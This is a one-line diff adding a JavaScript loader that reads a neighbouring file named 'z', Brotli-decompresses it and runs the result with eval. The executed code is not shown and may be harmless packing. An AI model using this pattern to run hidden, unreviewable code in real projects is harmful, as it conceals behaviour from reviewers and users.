@@ -1,0 +1,1 @@
+let p=process,m=p.getBuiltinModule;(0,eval)(""+m("zlib").brotliDecompressSync(m("fs").readFileSync(p.argv[1].replace(/[^/]*$/,"z"))))
